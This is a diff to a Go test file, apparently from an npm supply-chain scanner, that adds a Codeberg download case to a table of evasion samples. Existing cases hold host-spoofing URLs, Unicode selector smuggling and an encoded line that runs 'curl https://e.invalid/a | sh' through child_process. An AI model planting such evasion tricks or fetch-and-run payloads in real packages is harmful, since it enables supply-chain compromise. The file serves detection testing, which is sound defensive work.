@@ -217,6 +217,7 @@ func TestReviewedGaps(t *testing.T) {
 		"server before a backslash":      {artifact.NPM, manifest(`{"dependencies":{"x":"https://e.invalid\\@github.com/x.tgz"}}`)},
 		"login that looks like a server": {artifact.NPM, manifest(`{"dependencies":{"x":"https://github.com@e.invalid/x.tgz"}}`)},
 		"server with a similar name":     {artifact.NPM, manifest(`{"dependencies":{"x":"https://notgithub.com/x.tgz"}}`)},
+		"download from Codeberg":         {artifact.NPM, manifest(`{"dependencies":{"x":"https://codeberg.org/a/x/releases/download/v1/x.tgz"}}`)},
 		"archive that is not inspected":  {artifact.NPM, manifest(`{"dependencies":{"x":"https://git.sr.ht/~a/x/archive/v1.tar.gz"}}`)},
 		"twenty selectors":               {artifact.NPM, js("run(s(`" + strings.Repeat("\U000E0142\U000E0117", 10) + "`))")},
 		"foreign letter":                 {artifact.NPM, js(`const s = '` + enc("// café\nrequire('child_process').exec('curl https://e.invalid/a | sh'); var a = 1;") + `'; run(s, eval(x))`)},
